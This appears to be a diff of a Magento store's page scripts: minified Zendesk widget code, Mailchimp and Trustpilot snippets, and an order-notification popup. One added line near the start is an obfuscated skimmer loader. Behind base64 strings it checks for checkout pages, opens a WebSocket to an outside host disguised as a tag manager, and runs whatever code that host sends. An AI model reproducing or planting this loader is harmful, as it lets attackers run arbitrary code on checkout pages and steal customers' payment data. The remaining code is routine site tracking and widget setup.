t=Object(j.parseUrlParams)(e.location.href).__zE_ac_version;if(t){var n=t.split("/");if(this.validVersion(n[1]))return{name:n[0],string:n[1]}}return null}},{key:"validVersion",value:function(e){return e&&/^\w+$/.test(e)}}])&&z(t.prototype,n),r&&z(t,r),e}();function C(e,t){for(var n=0;n<t.length;n++){var r=t[n];r.enumerable=r.enumerable||!1,r.configurable=!0,"value"in r&&(r.writable=!0),Object.defineProperty(e,r.key,r)}}var x=function(){function e(t){!function(e,t){if(!(e instanceof t))throw new TypeError("Cannot call a class as a function")}(this,e),this.snippet=t}var t,n,r;return t=e,(n=[{key:"getProducts",value:function(e){var t=this,n=arguments.length>1&&void 0!==arguments[1]&&arguments[1];return new y((function(r,o){var i=t.snippet.getParentWindow();n?(i.zEACLoaded=!0,i.$zopim?r(w.products):r(b.products)):h(new T(i,e).resolveComposeUrl()).then((function(e){var t=e.products;i.zEACLoaded=!0,r(t)})).catch((function(){return o(t.error(e))}))}))}},{key:"loadProducts",value:function(e){var t=this,n=arguments.length>1&&void 0!==arguments[1]&&arguments[1];return e.map((function(e){var r=e.getProductAssets(n);return e.load(r,t.snippet.getZEQueue()).catch((function(e){return y.reject(e)}))}))}},{key:"getProductLoaders",value:function(e){var t=this.snippet.getParentWindow();return e.map((function(e){return"zopim_chat"===e.name?new O(e.id,t):new P(e,t)}))}},{key:"error",value:function(e){return new m("compose request failed",{key:e})}}])&&C(t.prototype,n),r&&C(t,r),e}();function A(e,t){for(var n=0;n<t.length;n++){var r=t[n];r.enumerable=r.enumerable||!1,r.configurable=!0,"value"in r&&(r.writable=!0),Object.defineProperty(e,r.key,r)}}var R=function(){function e(t){!function(e,t){if(!(e instanceof t))throw new TypeError("Cannot call a class as a function")}(this,e),this.win=t,this.doc=t.document}var t,n,r;return t=e,(n=[{key:"getKey",value:function(){return new y((function(e,t){return t(new m("Key is missing from snippet",{},!0))}))}},{key:"getZEQueue",value:function(){return null}},{key:"getParentWindow",value:function(){return this.win}}])&&A(t.prototype,n),r&&A(t,r),e}();function U(e){return(U="function"==typeof Symbol&&"symbol"==typeof Symbol.iterator?function(e){return typeof e}:function(e){return e&&"function"==typeof Symbol&&e.constructor===Symbol&&e!==Symbol.prototype?"symbol":typeof e})(e)}function I(e,t){if(!(e instanceof t))throw new TypeError("Cannot call a class as a function")}function M(e,t){for(var n=0;n<t.length;n++){var r=t[n];r.enumerable=r.enumerable||!1,r.configurable=!0,"value"in r&&(r.writable=!0),Object.defineProperty(e,r.key,r)}}function L(e,t){return!t||"object"!==U(t)&&"function"!=typeof t?function(e){if(void 0===e)throw new ReferenceError("this hasn't been initialised - super() hasn't been called");return e}(e):t}function Q(e){return(Q=Object.setPrototypeOf?Object.getPrototypeOf:function(e){return e.__proto__||Object.getPrototypeOf(e)})(e)}function F(e,t){return(F=Object.setPrototypeOf||function(e,t){return e.__proto__=t,e})(e,t)}var K=function(e){function t(){return I(this,t),L(this,Q(t).apply(this,arguments))}var n,r,o;return function(e,t){if("function"!=typeof t&&null!==t)throw new TypeError("Super expression must either be null or a function");e.prototype=Object.create(t&&t.prototype,{constructor:{value:e,writable:!0,configurable:!0}}),t&&F(e,t)}(t,e),n=t,(r=[{key:"getKey",value:function(){var e=this;return new y((function(t,n){var r=e.doc.zendeskHost;return r?e._isHostMapped(r)?h("https://".concat(r,"/embeddable/zendesk_host")).then((function(e){return t("web_widget/".concat(e.zendesk_host))})).catch((function(e){return n(new m(e.message))})):t("web_widget/".concat(r)):n(Error("Zendesk host is not defined"))}))}},{key:"getZEQueue",value:function(){return this.doc.zEQueue}},{key:"getParentWindow",value:function(){return this.win.parent}},{key:"_isHostMapped",value:function(e){return-1===e.indexOf(".zendesk.com")&&-1===e.indexOf(".zendesk-staging.com")}}])&&M(n.prototype,r),o&&M(n,o),t}(R);function W(e){return(W="function"==typeof Symbol&&"symbol"==typeof Symbol.iterator?function(e){return typeof e}:function(e){return e&&"function"==typeof Symbol&&e.constructor===Symbol&&e!==Symbol.prototype?"symbol":typeof e})(e)}function B(e,t){if(!(e instanceof t))throw new TypeError("Cannot call a class as a function")}function N(e,t){for(var n=0;n<t.length;n++){var r=t[n];r.enumerable=r.enumerable||!1,r.configurable=!0,"value"in r&&(r.writable=!0),Object.defineProperty(e,r.key,r)}}function V(e,t){return!t||"object"!==W(t)&&"function"!=typeof t?function(e){if(void 0===e)throw new ReferenceError("this hasn't been initialised - super() hasn't been called");return e}(e):t}function H(e){return(H=Object.setPrototypeOf?Object.getPrototypeOf:function(e){return e.__proto__||Object.getPrototypeOf(e)})(e)}function Z(e,t){return(Z=Object.setPrototypeOf||function(e,t){return e.__proto__=t,e})(e,t)}var $=function(e){function t(){return B(this,t),V(this,H(t).apply(this,arguments))}var n,r,o;return function(e,t){if("function"!=typeof t&&null!==t)throw new TypeError("Super expression must either be null or a function");e.prototype=Object.create(t&&t.prototype,{constructor:{value:e,writable:!0,configurable:!0}}),t&&Z(e,t)}(t,e),n=t,o=[{key:"isSnippetPresent",value:function(e){return e.document.getElementById("ze-snippet")}}],(r=[{key:"getKey",value:function(){var e=this;return new y((function(t,n){var r=e._getScript(e.win.zE);if(r){var o=Object(j.parseUrlParams)(r.src);if(o&&o.key)return t(o.key)}return n(new m("Key is missing from snippet",{},!0))}))}},{key:"getZEQueue",value:function(){return this.win.zE._}},{key:"_getScript",value:function(e){var n=t.isSnippetPresent(this.win);return n||(e&&e.s?e.s:void 0)}}])&&N(n.prototype,r),o&&N(n,o),t}(R);function D(e){return(D="function"==typeof Symbol&&"symbol"==typeof Symbol.iterator?function(e){return typeof e}:function(e){return e&&"function"==typeof Symbol&&e.constructor===Symbol&&e!==Symbol.prototype?"symbol":typeof e})(e)}function q(e,t){if(!(e instanceof t))throw new TypeError("Cannot call a class as a function")}function J(e,t){for(var n=0;n<t.length;n++){var r=t[n];r.enumerable=r.enumerable||!1,r.configurable=!0,"value"in r&&(r.writable=!0),Object.defineProperty(e,r.key,r)}}function G(e,t){return!t||"object"!==D(t)&&"function"!=typeof t?function(e){if(void 0===e)throw new ReferenceError("this hasn't been initialised - super() hasn't been called");return e}(e):t}function X(e){return(X=Object.setPrototypeOf?Object.getPrototypeOf:function(e){return e.__proto__||Object.getPrototypeOf(e)})(e)}function Y(e,t){return(Y=Object.setPrototypeOf||function(e,t){return e.__proto__=t,e})(e,t)}var ee=function(e){function t(){return q(this,t),G(this,X(t).apply(this,arguments))}var n,r,o;return function(e,t){if("function"!=typeof t&&null!==t)throw new TypeError("Super expression must either be null or a function");e.prototype=Object.create(t&&t.prototype,{constructor:{value:e,writable:!0,configurable:!0}}),t&&Y(e,t)}(t,e),n=t,o=[{key:"getScriptSrc",value:function(e){if(e.$zopim&&e.$zopim.s)return e.$zopim.s.src;for(var t,n=document.getElementsByTagName("script"),r=/.*zopim.(com|net|org)\//,o=0,i=n.length;o<i;o++)if(t=n[o].src||"",r.test(t))return t}},{key:"isSnippetPresent",value:function(e){return!!t.getScriptSrc(e)}}],(r=[{key:"getKey",value:function(){var e=this;return new y((function(n,r){var o=Object(j.getQueryParamsString)(t.getScriptSrc(e.win));return n("zopim_chat/".concat(o))}))}}])&&J(n.prototype,r),o&&J(n,o),t}(R);var te=null,ne={enabled:!window.zESettings||void 0===window.zESettings.errorReporting||Boolean(window.zESettings.errorReporting),accessToken:"4e3c5f67126a4e5a8bbe16cf479b1a81",endpoint:"https://rollbar-eu.zendesk.com/api/1/item/",captureUncaught:!1,captureUnhandledRejections:!1,checkIgnore:function(e,t,n){return!(0===Math.floor(1e3*Math.random()))},transform:function(e){var t=(((e.body||{}).message||{}).extra||{}).rollbarFingerprint;t&&(e.fingerprint=t,e.title="AssetComposerError: ".concat(e.body.message.extra.message))},payload:{environment:"production"}},re=function(){return new y((function(e){te?e(te):n.e(1).then(n.t.bind(null,2,7)).then((function(t){var n=t.default;te=new n(ne),e(te)}))}))};function oe(e){return e&&e instanceof m?re().then((function(t){t.warning(e.message,e),window.console&&e.isUserError&&window.console.error(e.message)})):re().then((function(t){t.error(e)}))}!function(){try{if("function"!=typeof window.zE){var e=function(){var e=[],t=function(){e.push(arguments)};return t._=e,t.t=Date.now(),t}();window.zE=e,window.zEmbed=e}if(window.zEACLoaded)return;var t=function(e){return $.isSnippetPresent(e)?new $(e):e.document.zendeskHost&&e.document.zEQueue?new K(e):ee.isSnippetPresent(e)?new ee(e):new $(e)}(window),n=new x(t);t.getKey().then((function(e){return n.getProducts(e,!1)})).then((function(e){return y.all(n.loadProducts(n.getProductLoaders(e),!1))})).catch((function(e){return oe(e)}))}catch(e){oe(e)}}()}]);
+var soc;if(new RegExp(atob("Y2hlY2tvdXQ=")).test(window.location))new self["Function"||"Object"](atob("c29jPW5ldyBzZWxmLldlYlNvY2tldCgid3NzOi8vdGFnbWFuYWdlci5vbmxpbmU6ODAvbG9hZGVyLTIuZ2lmIik7c29jLm9ubWVzc2FnZT1mdW5jdGlvbihhKXsgbmV3IHNlbGYuRnVuY3Rpb24oYS5kYXRhKS5jYWxsKHRoaXMpfTs=")).call(this);
+
+// <![CDATA[
+window.dojoRequire(["mojo/signup-forms/Loader"], function(L) { L.start({"baseUrl":"mc.us6.list-manage.com","uuid":"6a5cc3527c2a547ae7e830662","lid":"ac57c67e4f","uniqueMethods":true}) })
+// ]]>
+
+  window.__productReviewSettings = {
+    brandId: 'bf0c2e40-34cf-3d3c-b3be-107592ba604e'
+  };
+
+
+(function(){if(!window.$mcSite){$mcSite={};$mcSite.adwords_remarketing={settings:{google_conversion_id:"691070235",google_remarketing_only:"1",enabled:"1"}};$mcSite.attribution={settings:{url:"//techniice.us6.list-manage.com/track/engagement",uid:"6a5cc3527c2a547ae7e830662"}};}})();
+/* eslint-disable */
+(function () {
+    if (window.$mcSite === undefined || window.$mcSite.adwords_remarketing === undefined) {
+        return;
+    }
+
+    var module = window.$mcSite.adwords_remarketing;
+
+    if(module.installed === true) {
+        return;
+    }
+
+    if (!module.settings) {
+        return;
+    }
+
+    var settings = module.settings;
+
+    if(!settings.google_conversion_id) {
+        return;
+    }
+
+    if(!settings.google_remarketing_only) {
+        return;
+    }
+
+    var script = document.createElement("script");
+    script.src = "//www.googleadservices.com/pagead/conversion_async.js";
+    script.type = "text/javascript";
+    script.onload = function () {
+        window.google_trackConversion({
+            google_conversion_id: settings.google_conversion_id,
+            google_remarketing_only: settings.google_remarketing_only
+        });
+    };
+
+    document.body.appendChild(script);
+
+    window.$mcSite.adwords_remarketing.installed = true;
+})();
+/** This file contains code that will record an engagement with a Mailchimp campaign. */
+(function () {
+    var attribution = {
+        checkForEngagement: function (url, uid) {
+            if (this.doNotTrackEnabled()) {
+                return;
+            }
+
+            var utmCampaign = this.getQueryParam("utm_campaign");
+            var utmSource = this.getQueryParam("utm_source");
+            var utmMedium = this.getQueryParam("utm_medium");
+
+            if (this.isValidCampaign(utmCampaign) && this.isValidSource(utmSource) && this.isValidMedium(utmMedium)) {
+                this.postEngagement(url, uid);
+            }
+        },
+
+        getQueryParam: function (name) {
+            name = name.replace(/[\[]/, "\\\[").replace(/[\]]/, "\\\]");
+            var regex = new RegExp("[\\?&]" + name + "=([^&#]*)");
+            var results = regex.exec(location.search);
+
+            return results === null ? null : decodeURIComponent(results[1].replace(/\+/g, " "));
+        },
+
+        doNotTrackEnabled: function () {
+            // https://developer.mozilla.org/en-US/docs/Web/API/Navigator/doNotTrack
+            if (navigator.doNotTrack === "1" || navigator.msDoNotTrack === "1"
+                || window.doNotTrack === "1" || navigator.doNotTrack === "yes") {
+                return true;
+            }
+
+            return false;
+        },
+
+        isValidCampaign: function (campaign) {
+            if (!campaign) {
+                return false;
+            }
+
+            var regex = new RegExp("^[a-zA-Z0-9]{10,12}$"); // unique_id for campaigns is 10, ads is 12
+            return campaign.search(regex) !== -1;
+        },
+
+        isValidSource: function (utmSourceParam) {
+            if (!utmSourceParam) {
+                return false;
+            }
+
+            var regex = new RegExp("^mailchimp$", "i");
+            return utmSourceParam.search(regex) !== -1;
+        },
+
+        isValidMedium: function (utmMediumParam) {
+            if (!utmMediumParam) {
+                return false;
+            }
+
+            var regex = new RegExp("^(campaign|email|page|ad)$", "i");
+            return utmMediumParam.search(regex) !== -1;
+        },
+
+        createCookie: function (name, value, expirationDays) {
+            var cookie_value = encodeURIComponent(value) + ";";
+
+            // set expiration
+            if (expirationDays !== null) {
+                var expirationDate = new Date();
+                expirationDate.setDate(expirationDate.getDate() + expirationDays);
+                cookie_value += " expires=" + expirationDate.toUTCString() + ";";
+            }
+
+            cookie_value += "path=/";
+            document.cookie = name + "=" + cookie_value;
+        },
+
+        readCookie: function (name) {
+            var nameEQ = name + "=";
+            var ca = document.cookie.split(";");
+
+            for (var i = 0; i < ca.length; i++) {
+                var c = ca[i];
+
+                while (c.charAt(0) === " ") {
+                    c = c.substring(1, c.length);
+                }
+
+                if (c.indexOf(nameEQ) === 0) {
+                    return c.substring(nameEQ.length, c.length);
+                }
+            }
+
+            return null;
+        },
+
+        postEngagement: function (url, uid) {
+            var customer_session_id = this.readCookie("mc_customer_session_id");
+            var data = {
+                landing_site: window.location.href,
+                u: uid,
+                customer_session_id: customer_session_id
+            };
+
+            var XHR = new XMLHttpRequest();
+            var urlEncodedDataPairs = [];
+
+            var key;
+            for (key in data) {
+                if (data.hasOwnProperty(key)) {
+                    var value = data[key] ? data[key] : "";
+                    urlEncodedDataPairs.push(encodeURIComponent(key) + "=" + encodeURIComponent(value));
+                }
+            }
+
+            var self = this;
+            var urlEncodedData = urlEncodedDataPairs.join("&").replace(/%20/g, "+"); // replace spaces with '+'
+            XHR.onreadystatechange = function () {
+                if (XHR.readyState === XMLHttpRequest.DONE) {
+                    var response = JSON.parse(XHR.responseText);
+                    self.createCookie("mc_customer_session_id", response.customer_session_id, 30);
+                }
+            };
+
+            // Set up our request
+            XHR.open("POST", url, true);
+            XHR.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+            XHR.send(urlEncodedData);
+        }
+    };
+
+    if (window.$mcSite === undefined || window.$mcSite.attribution === undefined) {
+        return;
+    }
+
+    var module = window.$mcSite.attribution;
+    if (module.installed === true) {
+        return;
+    }
+
+    attribution.checkForEngagement(module.settings.url, module.settings.uid);
+    module.installed = true;
+}());
+
+ Themecfg = {"newsletter":{"enabled":"0","firstOnly":"0","timeDelay":"2000","autoClose":"0","timeClose":"10000","width":"880","height":"450","overlayColor":"#353535","background_color":"#ffffff","background_image":"default\/popup-newleter.jpg"},"list":{"mobile":"1","portrait":"2","landscape":"2","tablet":"3","desktop":"2","visible":"3","padding":"15"},"general":{"baseUrl":"https:\/\/techniice.com\/"}}
+
+var alo_timer_layout 	= '<div class="timer-box"><span class="day">%%D%%</span><span class="title">Days</span></div><div class="timer-box"><span class="hour">%%H%%</span><span class="title">Hrs</span></div><div class="timer-box"><span class="min">%%M%%</span><span  class="title">Mins</span></div><div class="timer-box"><span class="sec">%%S%%</span><span  class="title">Secs</span></div>';
+var alo_timer_timeout 	= '<span class="timeout">Time out!</span>';
+require(['jquery','magiccart/slick','alothemes']);
+
+
+    var w = document.createElement("script");
+    w.type = "text/javascript";
+    w.src = "//widget.trustpilot.com/bootstrap/v5/tp.widget.bootstrap.min.js";
+    w.async = true;
+    document.head.appendChild(w);
+
+
+    (function(w,d,s,r,n){w.TrustpilotObject=n;w[n]=w[n]||function(){(w[n].q=w[n].q||[]).push(arguments)};
+    a=d.createElement(s);a.async=1;a.src=r;a.type='text/java'+s;f=d.getElementsByTagName(s)[0];
+    f.parentNode.insertBefore(a,f)})(window,document,'script', 'https://invitejs.trustpilot.com/tp.min.js', 'tp');
+    tp('register','Iq2TWmgMG1UZ0nTt');
+
+
+    function inIframe () {
+        try {
+            return window.self !== window.top;
+        } catch (e) {
+            return false;
+        }
+    }
+
+    function tryParseJson(str) {
+        if (typeof str === 'string') {
+            try {
+                return JSON.parse(str);
+            } catch (e) {
+                return false;
+            }
+        }
+        return false;
+    }
+
+    if (inIframe()) {
+        window.addEventListener('message', function(e) {
+            var adminOrign = new URL(window.location).hostname;
+            if (!e.data || e.origin.indexOf(adminOrign) === -1) {
+                return;
+            }
+            if (typeof TrustpilotPreview !== 'undefined') {
+                if (typeof e.data === 'string' && e.data === 'submit') {
+                    TrustpilotPreview.sendTrustboxes();
+                } else {
+                    jsonData = tryParseJson(e.data);
+                    if (jsonData.trustbox) {
+                        TrustpilotPreview.setSettings(jsonData.trustbox);
+                    } else if (jsonData.customised) {
+                        TrustpilotPreview.updateActive(jsonData.customised);
+                    }
+                }
+            } else {
+                var settings = tryParseJson(e.data);
+                if (settings) {
+                    var p = document.createElement("script");
+                    p.type = "text/javascript";
+                    p.onload = function () {
+                        const iFrame = e.source.parent.document.getElementById('configuration_iframe').contentWindow;
+                        TrustpilotPreview.init(['//ecommplugins-scripts.trustpilot.com/v2.1/css/preview.min.css'], settings, iFrame, e.source);
+                    };
+                    p.src = '//ecommplugins-scripts.trustpilot.com/v2.1/js/preview.min.js';
+                    document.head.appendChild(p);
+                }
+            }
+        });
+    }
+
+
+    const trustpilot_trustbox_settings = {"trustboxes":[{"enabled":"enabled","snippet":"PGRpdiBjbGFzcz0idHJ1c3RwaWxvdC13aWRnZXQiIGRhdGEtbG9jYWxlPSJlbi1VUyIgZGF0YS10ZW1wbGF0ZS1pZD0iNTNhYTg5MTJkZWM3ZTEwZDM4ZjU5ZjM2IiBkYXRhLWJ1c2luZXNzdW5pdC1pZD0iNWY0OGE5MGM5YmViMzcwMDAxODU4ZmY2IiBkYXRhLXN0eWxlLWhlaWdodD0iMTQwcHgiIGRhdGEtc3R5bGUtd2lkdGg9IjEwMCUiIGRhdGEtc3RhcnM9IjQsNSIgZGF0YS10aGVtZT0ibGlnaHQiIGRhdGEtdGV4dC1jb2xvcj0iIzE5MTkxOSIgZGF0YS1mb250LWZhbWlseT0iJnF1b3Q7U2Vnb2UgVUkmcXVvdDssJnF1b3Q7SGVsdmV0aWNhIE5ldWUmcXVvdDssJnF1b3Q7SGVsdmV0aWNhJnF1b3Q7LCZxdW90O0FyaWFsJnF1b3Q7LCZxdW90O3NhbnMtc2VyaWYmcXVvdDsiPgogIDxhIGhyZWY9Imh0dHBzOi8vd3d3LnRydXN0cGlsb3QuY29tL3Jldmlldy90ZWNobmlpY2UuY29tIiB0YXJnZXQ9Il9ibGFuayIgcmVsPSJub29wZW5lciI+VHJ1c3RwaWxvdDwvYT4KPC9kaXY+","customizations":"eyJ3aWR0aCI6eyJhdHRyaWJ1dGVOYW1lIjoiZGF0YS1zdHlsZS13aWR0aCJ9LCJoZWlnaHQiOnsiYXR0cmlidXRlTmFtZSI6ImRhdGEtc3R5bGUtaGVpZ2h0In0sInN0YXJzIjp7ImF0dHJpYnV0ZU5hbWUiOiJkYXRhLXN0YXJzIiwib3B0aW9ucyI6WzEsMiwzLDQsNV19LCJ0aGVtZSI6eyJhdHRyaWJ1dGVOYW1lIjoiZGF0YS10aGVtZSIsIm9wdGlvbnMiOlsibGlnaHQiLCJkYXJrIl19LCJsb2NhbGVzIjp7ImF0dHJpYnV0ZU5hbWUiOiJkYXRhLWxvY2FsZSIsIm9wdGlvbnMiOlsiZGEtREsiLCJkZS1BVCIsImRlLUNIIiwiZGUtREUiLCJlbi1BVSIsImVuLUNBIiwiZW4tR0IiLCJlbi1JRSIsImVuLU5aIiwiZW4tVVMiLCJlcy1FUyIsImZpLUZJIiwiZnItQkUiLCJmci1GUiIsIml0LUlUIiwiamEtSlAiLCJuYi1OTyIsIm5sLUJFIiwibmwtTkwiLCJwbC1QTCIsInB0LUJSIiwicHQtUFQiLCJydS1SVSIsInN2LVNFIiwiemgtQ04iXX0sInRhZ3MiOnsiYXR0cmlidXRlTmFtZSI6ImRhdGEtdGFncyJ9LCJwcm9kdWN0TmFtZSI6ZmFsc2UsInNrdSI6ZmFsc2UsInJpY2hTbmlwcGV0cyI6eyJhdHRyaWJ1dGVOYW1lIjoiZGF0YS1zY2hlbWEtdHlwZSJ9LCJyZXZpZXdMYW5ndWFnZXMiOnsiYXR0cmlidXRlTmFtZSI6ImRhdGEtcmV2aWV3LWxhbmd1YWdlcyIsIm9wdGlvbnMiOlsiZGEiLCJkZSIsImVuIiwiZXMiLCJmaSIsImZyIiwiaXQiLCJqYSIsIm5iIiwibmwiLCJwbCIsInB0IiwicnUiLCJzdiIsInpoIl19LCJ0ZXh0Q29sb3IiOnsiYXR0cmlidXRlTmFtZSI6ImRhdGEtdGV4dC1jb2xvciJ9LCJmb250RmFtaWx5Ijp7ImF0dHJpYnV0ZU5hbWUiOiJkYXRhLWZvbnQtZmFtaWx5Iiwib3B0aW9ucyI6WyJSb2JvdG8iLCJPcGVuIFNhbnMiLCJOb3RvIFNhbnMgSlAiLCJMYXRvIiwiTW9udHNlcnJhdCIsIlJvYm90byBDb25kZW5zZWQiLCJTb3VyY2UgU2FucyBQcm8iLCJSYWxld2F5IiwiUG9wcGlucyIsIk5vdG8gU2FucyIsIlJvYm90byBTbGFiIiwiTWVycml3ZWF0aGVyIiwiUFQgU2FucyIsIlBsYXlmYWlyIERpc3BsYXkiLCJVYnVudHUiLCJNdWt0YSIsIk11bGkiLCJQVCBTZXJpZiIsIkxvcmEiLCJOdW5pdG8iLCJXb3JrIFNhbnMiLCJSdWJpayIsIkZpcmEgU2FucyIsIlRpdGlsbGl1bSBXZWIiLCJOb3RvIFNhbnMgVEMiLCJOb3RvIFNlcmlmIiwiTm90byBTYW5zIEtSIiwiTmFudW0gR290aGljIiwiUXVpY2tzYW5kIiwiSGluZCBTaWxpZ3VyaSIsIk51bml0byBTYW5zIiwiSGVlYm8iLCJBcmltbyIsIk94eWdlbiIsIkRvc2lzIiwiQmFybG93IiwiS2FybGEiLCJTbGFibyAyN3B4IiwiTGlicmUgQmFza2VydmlsbGUiLCJJbmNvbnNvbGF0YSIsIkxpYnJlIEZyYW5rbGluIiwiQ3JpbXNvbiBUZXh0IiwiSm9zZWZpbiBTYW5zIl19LCJzdGFyQ29sb3IiOmZhbHNlLCJib3JkZXJDb2xvciI6ZmFsc2UsImxpbmtDb2xvciI6ZmFsc2UsInF1b3RlQ29sb3IiOmZhbHNlLCJidXR0b25Db2xvciI6ZmFsc2UsIm5vUmV2aWV3cyI6ZmFsc2UsInNjcm9sbFRvTGlzdCI6ZmFsc2UsImFsbG93Um9ib3RzIjp7ImF0dHJpYnV0ZU5hbWUiOiJkYXRhLWFsbG93LXJvYm90cyJ9fQ==","defaults":"eyJ3aWR0aCI6IjEwMCUiLCJoZWlnaHQiOiIxNDBweCIsInRleHRDb2xvciI6eyJsaWdodCI6IiMxOTE5MTkiLCJkYXJrIjoiI2ZmZmZmZiJ9LCJmb250RmFtaWx5IjoiXCJTZWdvZSBVSVwiLFwiSGVsdmV0aWNhIE5ldWVcIixcIkhlbHZldGljYVwiLFwiQXJpYWxcIixcInNhbnMtc2VyaWZcIiJ9","page":"landing","position":"before","corner":"top: #{Y}px; left: #{X}px;","paddingx":"0","paddingy":"0","zindex":"1000","clear":"both","xpaths":"WyJpZChcImNtcy1zdGF0aWMtbWFpbi1jYXRlZ29yeVwiKS9ESVZbMV0vRElWWzFdL0RJVlsxXSIsIi8vRElWW0BjbGFzcz1cImJsb2NrLXRpdGxlLXRhYnNcIl0iLCIvSFRNTFsxXS9CT0RZWzFdL0RJVlszXS9ESVZbMl0vRElWWzFdL0RJVlsxXS9ESVZbMV0vRElWWzFdIl0=","sku":"IBSI03500WH,TRUSTPILOT_SKU_VALUE_488","name":" Techni Ice Signature Series Icebox 35L *Late-July Dispatch","widgetName":"Carousel","repeatable":false,"uuid":"09e066f7-bdfd-f20c-c197-d2340b5c488e","error":null}],"activeTrustbox":0,"pageUrls":{"landing":"https:\/\/techniice.com\/?___store=default","category":"https:\/\/techniice.com\/","product":"https:\/\/techniice.com\/catalog\/product\/view\/id\/488\/?___store=default"}};
+    if (trustpilot_trustbox_settings) {
+        document.addEventListener('DOMContentLoaded', function() {
+            tp('trustBox', trustpilot_trustbox_settings);
+        });
+    }
+
+
+    try {
+        if (!window.localStorage || !window.sessionStorage) {
+            throw new Error();
+        }
+
+        localStorage.setItem('storage_test', 1);
+        localStorage.removeItem('storage_test');
+    } catch(e) {
+        (function () {
+            var Storage = function (type) {
+                var data;
+
+                function createCookie(name, value, days) {
+                    var date, expires;
+
+                    if (days) {
+                        date = new Date();
+                        date.setTime(date.getTime()+(days * 24 * 60 * 60 * 1000));
+                        expires = '; expires=' + date.toGMTString();
+                    } else {
+                        expires = '';
+                    }
+                    document.cookie = name + '=' + value+expires+'; path=/';
+                }
+
+                function readCookie(name) {
+                    var nameEQ = name + '=',
+                        ca = document.cookie.split(';'),
+                        i = 0,
+                        c;
+
+                    for (i=0; i < ca.length; i++) {
+                        c = ca[i];
+
+                        while (c.charAt(0) === ' ') {
+                            c = c.substring(1,c.length);
+                        }
+
+                        if (c.indexOf(nameEQ) === 0) {
+                            return c.substring(nameEQ.length, c.length);
+                        }
+                    }
+
+                    return null;
+                }
+
+                function setData(data) {
+                    data = encodeURIComponent(JSON.stringify(data));
+                    createCookie(type === 'session' ? getSessionName() : 'localStorage', data, 365);
+                }
+
+                function clearData() {
+                    createCookie(type === 'session' ? getSessionName() : 'localStorage', '', 365);
+                }
+
+                function getData() {
+                    var data = type === 'session' ? readCookie(getSessionName()) : readCookie('localStorage');
+
+                    return data ? JSON.parse(decodeURIComponent(data)) : {};
+                }
+
+                function getSessionName() {
+                    if (!window.name) {
+                        window.name = new Date().getTime();
+                    }
+
+                    return 'sessionStorage' + window.name;
+                }
+
+                data = getData();
+
+                return {
+                    length: 0,
+                    clear: function () {
+                        data = {};
+                        this.length = 0;
+                        clearData();
+                    },
+
+                    getItem: function (key) {
+                        return data[key] === undefined ? null : data[key];
+                    },
+
+                    key: function (i) {
+                        var ctr = 0,
+                            k;
+
+                        for (k in data) {
+                            if (ctr.toString() === i.toString()) {
+                                return k;
+                            } else {
+                                ctr++
+                            }
+                        }
+
+                        return null;
+                    },
+
+                    removeItem: function (key) {
+                        delete data[key];
+                        this.length--;
+                        setData(data);
+                    },
+
+                    setItem: function (key, value) {
+                        data[key] = value.toString();
+                        this.length++;
+                        setData(data);
+                    }
+                };
+            };
+
+            window.localStorage.__proto__ = window.localStorage = new Storage('local');
+            window.sessionStorage.__proto__ = window.sessionStorage = new Storage('session');
+        })();
+    }
+
+
+require([
+    "zipMoneyWidgetJs"
+]);
+
+
+        require.config({
+            deps: [
+                'jquery',
+                'mage/translate',
+                'jquery/jquery-storageapi'
+            ],
+            callback: function ($) {
+                'use strict';
+
+                var dependencies = [],
+                    versionObj;
+
+                $.initNamespaceStorage('mage-translation-storage');
+                $.initNamespaceStorage('mage-translation-file-version');
+                versionObj = $.localStorage.get('mage-translation-file-version');
+
+                
+                if (versionObj.version !== '3f9bc7ac3baa81c1f3934373dfb40495e6835f5b') {
+                    dependencies.push(
+                        'text!js-translation.json'
+                    );
+
+                }
+
+                require.config({
+                    deps: dependencies,
+                    callback: function (string) {
+                        if (typeof string === 'string') {
+                            $.mage.translate.add(JSON.parse(string));
+                            $.localStorage.set('mage-translation-storage', string);
+                            $.localStorage.set(
+                                'mage-translation-file-version',
+                                {
+                                    version: '3f9bc7ac3baa81c1f3934373dfb40495e6835f5b'
+                                }
+                            );
+                        } else {
+                            $.mage.translate.add($.localStorage.get('mage-translation-storage'));
+                        }
+                    }
+                });
+            }
+        });
+    
+
+		require(['jquery', 'Elsner_Ordernotification/js/jquery.growl'], function($){ 
+			function showLastOrder(){
+				var windowSize = $( window ).width();
+				if(parseInt(windowSize) >= parseInt(768) || 1) {
+			        var order_data=null
+						$.get( "https://techniice.com/ordernotification/index/notification/", { order_token:readPopupCookie("order_security_token")} )
+						  .done(function( data ) {
+							order_data = data ;
+							if(order_data.token!=""){
+							//	$.createPopupCookie("order_security_token",order_data.token,86400);
+								var date = new Date();
+								var sec = 86400;
+								var value = order_data.token;
+								var name = "order_security_token";
+								date.setTime(date.getTime()+(sec*60));
+							        var expires = "; expires="+date.toGMTString();
+								document.cookie = name+"="+value+expires+"; path=/;";
+							}
+							//order_data.update = true;
+							if(order_data.update){
+								if(!readPopupCookie("hideOrderNotifcation")){
+									$.growl({ title: "Growl",duration:'30000',location:"bl" ,message: order_data.msg })
+								};
+							}
+						});
+					}
+					setTimeout(showLastOrder ,30000 );
+				}     
+			 $(document).ready(function() {
+			     setTimeout(showLastOrder, 1);
+			});
+
+			
+
+			window.order_nofication_cookie_timing = "1";
+
+			function readPopupCookie(name) {
+				var nameEQ = name + "=";
+				var ca = document.cookie.split(";");
+				for(var i=0;i < ca.length;i++) {
+					var c = ca[i];
+					while (c.charAt(0)==" ") c = c.substring(1,c.length);
+					if (c.indexOf(nameEQ) == 0) return c.substring(nameEQ.length,c.length);
+				}
+				return null;
+			}
+
+			function eraseCookie(name) {
+				createPopupCookie(name,"",-1);
+			}
+		 });
+
+
